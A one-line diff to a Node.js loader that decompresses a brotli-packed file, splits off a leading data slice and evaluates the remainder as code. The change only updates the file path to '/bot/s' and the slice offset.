@@ -1,1 +1,1 @@
-D=require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/s'));W=D.slice(0,1480);eval(D.slice(1480)+'')
+D=require('zlib').brotliDecompressSync(require('fs').readFileSync('/bot/s'));W=D.slice(0,903);eval(D.slice(903)+'')
